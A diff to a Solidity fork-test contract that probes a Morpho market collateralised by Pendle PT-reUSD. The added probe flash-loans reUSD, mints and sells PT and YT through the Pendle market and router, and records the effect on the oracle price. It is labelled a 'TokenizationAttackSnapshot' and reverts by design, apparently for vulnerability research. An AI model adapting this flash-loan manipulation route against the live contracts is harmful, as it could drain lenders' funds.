@@ -46,6 +46,22 @@ interface IYieldTokenPTReUSD is IERC20PTReUSD {
     function mintPY(address receiverPT,address receiverYT) external returns (uint256);
     function redeemPY(address receiver) external returns (uint256);
 }
+struct PendleOrderPTReUSD {
+    uint256 salt; uint256 expiry; uint256 nonce; uint8 orderType; address token;
+    address YT; address maker; address receiver; uint256 makingAmount;
+    uint256 lnImpliedRate; uint256 failSafeRate; bytes permit;
+}
+struct PendleFillOrderPTReUSD { PendleOrderPTReUSD order; bytes signature; uint256 makingAmount; }
+struct PendleLimitDataPTReUSD {
+    address limitRouter; uint256 epsSkipMarket;
+    PendleFillOrderPTReUSD[] normalFills;
+    PendleFillOrderPTReUSD[] flashFills;
+    bytes optData;
+}
+interface IPendleRouterPTReUSD {
+    function swapExactYtForSy(address receiver,address market,uint256 exactYtIn,uint256 minSyOut,PendleLimitDataPTReUSD calldata limit)
+        external returns (uint256 netSyOut,uint256 netSyFee);
+}
 interface IPYIndexPTReUSD {
     function pyIndexStored() external view returns (uint256);
     function pyIndexLastUpdatedBlock() external view returns (uint256);
@@ -58,6 +74,8 @@ contract PTReUSDForkProbe {
     address constant USDT = 0xdAC17F958D2ee523a2206206994597C13D831ec7;
     address constant REUSD = 0x5086bf358635B81D8C47C66d1C8b9E567Db70c72;
     address constant YT_TOKEN = 0x953eF92d2FbFdB204f3004Ed6E45a7a45e63b58D;
+    address constant PENDLE_ROUTER = 0x888888888889758F76e7103c6CbF23ABbF58F946;
+    address constant PENDLE_LIMIT_ROUTER = 0x000000000000c9B3E2C3Ec88B1B4c0cD853f4321;
     address constant PT_REUSD = 0x5fa2b8E778eefC416811cD13322faC6eB36f29E0;
     address constant ORACLE = 0x500c08C14004dc62934be8923db02B47bA07E27f;
     address constant PENDLE_MARKET = 0x081e16e607D66C87066Ec56aa82dc98844BCB411;
@@ -67,7 +85,14 @@ contract PTReUSDForkProbe {
     uint256 constant LLTV = 0.915e18;
     uint256 internal callbackCount;
     address internal expectedFlashLoanToken;
+    uint256 internal probeReUsdReturned;
+    uint256 internal probeSyOut;
+    uint256 internal probePyMinted;
+    uint96 internal probeSpotLnRate;
+    uint256 internal probeOraclePrice;
+    bool internal probeRouterSucceeded;
     error OracleSnapshot(uint256 price,uint96 spotLnRate);
+    error TokenizationAttackSnapshot(uint256 flashloanAmount,uint256 reUsdReturned,uint256 syOut,uint256 pyMinted,uint96 spotLnRate,uint256 oraclePrice,bool routerSucceeded);
 
     event ForkMarketSnapshot(uint256 indexed blockNumber,address loanToken,address collateralToken,address oracle,uint256 lltv,uint256 oraclePrice,uint256 supplyAssets,uint256 borrowAssets,uint256 lastUpdate,uint256 morphoUsdtBalance);
     event OracleFeedSnapshot(address indexed feed,uint8 decimals,uint80 roundId,int256 answer,uint256 startedAt,uint256 updatedAt,uint80 answeredInRound,uint256 blockTimestamp,uint256 ageSeconds,bool timestampMissing,bool timestampInFuture);
@@ -79,6 +104,7 @@ contract PTReUSDForkProbe {
     event SpotSensitivitySnapshot(uint256 ptSold,uint256 oraclePriceBefore,uint256 oraclePriceAfter,uint96 spotLnRateAfter,uint256 oracleDeltaBps);
     event SYInputTokenSnapshot(address indexed token,uint8 decimals,uint256 morphoBalance,uint256 previewSharesFor1000Tokens);
     event ReUSDTokenizationRoundTrip(uint256 flashloanAmount,uint256 syMinted,uint256 pyMinted,uint256 syRedeemed,uint256 reUsdReturned,int256 netDelta);
+    event ReUSDPTYTRouteSnapshot(uint256 flashloanAmount,uint256 reUsdReturned,uint256 syOut,uint256 pyMinted,uint96 spotLnRateBefore,uint96 spotLnRateAfter,uint256 oraclePriceBefore,uint256 oraclePriceAfter,bool routerSucceeded);
 
     function setUp() public {
         vm.createSelectFork(vm.envString("RPC_URL"));
@@ -210,6 +236,55 @@ contract PTReUSDForkProbe {
         emit ReUSDTokenizationRoundTrip(reUsdAmount,syMinted,pyMinted,syRedeemed,reUsdReturned,int256(reUsdReturned)-int256(reUsdAmount));
     }
 
+    function _tokenizeSellPTAndYT(uint256 reUsdAmount) internal {
+        (address sy,address pt,address yt) = IPendleMarketPTReUSD(PENDLE_MARKET).readTokens();
+        require(sy == SY_TOKEN && pt == PT_REUSD && yt == YT_TOKEN,"Pendle token map mismatch");
+        (bool ok,bytes memory ret) = REUSD.call(abi.encodeWithSelector(bytes4(keccak256("approve(address,uint256)")),SY_TOKEN,reUsdAmount));
+        require(ok && (ret.length == 0 || (ret.length >= 32 && abi.decode(ret,(bool)))),"reUSD SY approval failed");
+        uint256 syMinted = ISYPTReUSD(SY_TOKEN).deposit(address(this),REUSD,reUsdAmount,0);
+        (ok,ret) = SY_TOKEN.call(abi.encodeWithSelector(bytes4(keccak256("transfer(address,uint256)")),YT_TOKEN,syMinted));
+        require(ok && (ret.length == 0 || (ret.length >= 32 && abi.decode(ret,(bool)))),"SY transfer to YT failed");
+        uint256 pyMinted = IYieldTokenPTReUSD(YT_TOKEN).mintPY(address(this),address(this));
+        (ok,ret) = PT_REUSD.call(abi.encodeWithSelector(bytes4(keccak256("transfer(address,uint256)")),PENDLE_MARKET,pyMinted));
+        require(ok && (ret.length == 0 || (ret.length >= 32 && abi.decode(ret,(bool)))),"PT transfer to Pendle market failed");
+        IPendleMarketPTReUSD(PENDLE_MARKET).swapExactPtForSy(address(this),pyMinted,bytes(""));
+        (ok,ret) = YT_TOKEN.call(abi.encodeWithSelector(bytes4(keccak256("approve(address,uint256)")),PENDLE_ROUTER,pyMinted));
+        require(ok && (ret.length == 0 || (ret.length >= 32 && abi.decode(ret,(bool)))),"YT router approval failed");
+        PendleFillOrderPTReUSD[] memory emptyNormal = new PendleFillOrderPTReUSD[](0);
+        PendleFillOrderPTReUSD[] memory emptyFlash = new PendleFillOrderPTReUSD[](0);
+        PendleLimitDataPTReUSD memory limit = PendleLimitDataPTReUSD(
+            PENDLE_LIMIT_ROUTER,0,emptyNormal,emptyFlash,bytes("")
+        );
+        (bool routerOk,bytes memory routerRet) = PENDLE_ROUTER.call(
+            abi.encodeWithSelector(
+                IPendleRouterPTReUSD.swapExactYtForSy.selector,
+                address(this),PENDLE_MARKET,pyMinted,0,limit
+            )
+        );
+        uint256 syBalance = IERC20PTReUSD(SY_TOKEN).balanceOf(address(this));
+        uint256 reUsdReturned;
+        if (routerOk) {
+            reUsdReturned = ISYPTReUSD(SY_TOKEN).redeem(address(this),syBalance,REUSD,0,false);
+        }
+        (,,uint96 spotAfter,,,) = _readPendleStorage();
+        uint256 oracleAfter = IOraclePTReUSD(ORACLE).price();
+        probeReUsdReturned = reUsdReturned;
+        probeSyOut = syBalance;
+        probePyMinted = pyMinted;
+        probeSpotLnRate = spotAfter;
+        probeOraclePrice = oracleAfter;
+        probeRouterSucceeded = routerOk;
+        if (!routerOk) {
+            revert TokenizationAttackSnapshot(reUsdAmount,0,syBalance,pyMinted,spotAfter,oracleAfter,false);
+        }
+        if (reUsdReturned < reUsdAmount) {
+            revert TokenizationAttackSnapshot(reUsdAmount,reUsdReturned,syBalance,pyMinted,spotAfter,oracleAfter,true);
+        }
+        (ok,ret) = REUSD.call(abi.encodeWithSelector(bytes4(keccak256("approve(address,uint256)")),MORPHO,reUsdAmount));
+        require(ok && (ret.length == 0 || (ret.length >= 32 && abi.decode(ret,(bool)))),"reUSD Morpho repayment approval failed");
+        routerRet;
+    }
+
     function _checkOjoDependencies() internal {
         IOjoPTFeedReUSD ojo = IOjoPTFeedReUSD(0xCC84c47214fa4e0945B1C467DcB6B0B144F5e329);
         address feed1 = ojo.FEED_1();
@@ -235,6 +310,44 @@ contract PTReUSDForkProbe {
         bool future = updatedAt > block.timestamp;
         uint256 age = (missing || future) ? type(uint256).max : block.timestamp-updatedAt;
         emit OracleFeedSnapshot(feed,agg.decimals(),roundId,answer,startedAt,updatedAt,answeredInRound,block.timestamp,age,missing,future);
+    }
+
+    function testReUSDFlashloanPTYTSellRouteEconomics() public {
+        uint256 amount = 100_000e18;
+        uint256 oracleBefore = IOraclePTReUSD(ORACLE).price();
+        (,,uint96 spotBefore,,,) = _readPendleStorage();
+        (bool ok,bytes memory result) = address(this).call(
+            abi.encodeWithSelector(this.probeReUSDSellPY.selector,amount)
+        );
+        require(!ok,"diagnostic probe should roll back");
+        require(result.length == 196,"unexpected tokenization snapshot payload");
+        bytes4 selector;
+        uint256 returnedAmount;
+        uint256 syOut;
+        uint256 pyMinted;
+        uint96 spotAfter;
+        uint256 oracleAfter;
+        bool routerSucceeded;
+        assembly {
+            selector := mload(add(result,32))
+            returnedAmount := mload(add(result,36))
+            syOut := mload(add(result,68))
+            pyMinted := mload(add(result,100))
+            spotAfter := mload(add(result,132))
+            oracleAfter := mload(add(result,164))
+            routerSucceeded := iszero(iszero(mload(add(result,196))))
+        }
+        require(selector == TokenizationAttackSnapshot.selector,"unexpected tokenization snapshot selector");
+        emit ReUSDPTYTRouteSnapshot(amount,returnedAmount,syOut,pyMinted,spotBefore,spotAfter,oracleBefore,oracleAfter,routerSucceeded);
+    }
+
+    function probeReUSDSellPY(uint256 amount) external {
+        require(msg.sender == address(this),"self-call only");
+        expectedFlashLoanToken = REUSD;
+        probeOraclePrice = IOraclePTReUSD(ORACLE).price();
+        (,,probeSpotLnRate,,,) = _readPendleStorage();
+        IMorphoPTReUSD(MORPHO).flashLoan(REUSD,amount,abi.encode(uint8(3)));
+        revert TokenizationAttackSnapshot(amount,probeReUsdReturned,probeSyOut,probePyMinted,probeSpotLnRate,probeOraclePrice,probeRouterSucceeded);
     }
 
     function testReUSDFlashLoanSYMintPYRoundTrip() public {
@@ -274,6 +387,10 @@ contract PTReUSDForkProbe {
         }
         if (data.length != 0 && abi.decode(data,(uint8)) == 2) {
             _tokenizeAndRedeemReUSD(assets);
+        }
+        if (data.length != 0 && abi.decode(data,(uint8)) == 3) {
+            _tokenizeSellPTAndYT(assets);
+            return;
         }
         address token = expectedFlashLoanToken == address(0) ? USDT : expectedFlashLoanToken;
         (bool ok,bytes memory result) = token.call(abi.encodeWithSelector(bytes4(keccak256("approve(address,uint256)")),MORPHO,assets));
